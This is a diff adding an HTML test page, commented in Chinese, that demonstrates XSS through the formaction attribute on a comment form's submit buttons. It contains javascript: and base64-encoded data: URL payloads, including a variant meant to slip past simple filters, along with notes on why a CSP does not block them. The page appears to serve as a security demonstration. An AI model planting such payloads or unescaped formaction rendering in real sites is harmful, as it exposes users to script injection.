@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <title>Formaction 测试</title>
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self'">
+</head>
+<body>
+    <h1>评论提交</h1>
+
+    <!-- 
+        攻击者可控点：
+        ?action=javascript:alert(1)
+    -->
+
+    <form method="POST" action="/submit">
+        <label>评论内容：
+            <textarea name="content"></textarea>
+        </label>
+
+        <!-- 看起来很正常的提交按钮 -->
+        <button type="submit">提交评论</button>
+
+        <!-- 恶意构造的按钮（攻击者可控） -->
+        <!-- 实际场景中，name 或 value 可能来自后端渲染 -->
+        <button 
+            type="submit"
+            name="preview"
+            formaction="javascript:alert(1)">
+            预览
+        </button>
+
+        <!-- 
+            另一种变体：通过 URL 参数控制
+            后端渲染逻辑：
+            <button type="submit" formaction="<%= userInput %>">预览</button>
+            
+            攻击者输入：
+            javascript:alert(document.domain)
+        -->
+
+        <!-- 再一种变体：base64 编码绕过“简单过滤” -->
+        <button 
+            type="submit"
+            formaction="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">
+            高级预览
+        </button>
+    </form>
+
+    <!-- 
+        浏览器行为：
+        1. 点击普通“提交评论” → POST /submit
+        2. 点击“预览” → 执行 javascript:alert(1)
+        3. 点击“高级预览” → 执行 data: URL 中的脚本
+        
+        注意：
+        - CSP 的 default-src 'self' 管不了 formaction 的 javascript:
+        - formaction 优先级高于 form 的 action
+        - 这是 HTML 规范，不是浏览器 bug
+    -->
+</body>
+</html>
